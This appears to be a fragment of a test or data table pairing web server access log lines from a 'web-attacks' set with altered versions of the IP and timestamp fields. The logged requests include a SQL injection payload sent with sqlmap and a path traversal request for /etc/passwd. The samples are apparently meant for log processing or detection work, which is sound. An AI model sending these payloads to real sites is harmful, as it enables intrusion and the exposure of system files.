 | web-attacks | ip | `web-attacks@4/1/2` | A:5: 192.0.2.183 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php?id=7%27%20OR%20%271%27=%271 HTTP/1.1" 403 199 "-" "sqlmap/1.7.2" => 192.0.2.222 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php |
 | web-attacks | timestamp | `web-attacks@4/3/1` | A:9: 203.0.113.203 - - [27/Oct/2025:15:49:58 +0000] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 200 1887 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" => 203.0.113.203 - - [27/Oct/2025: |
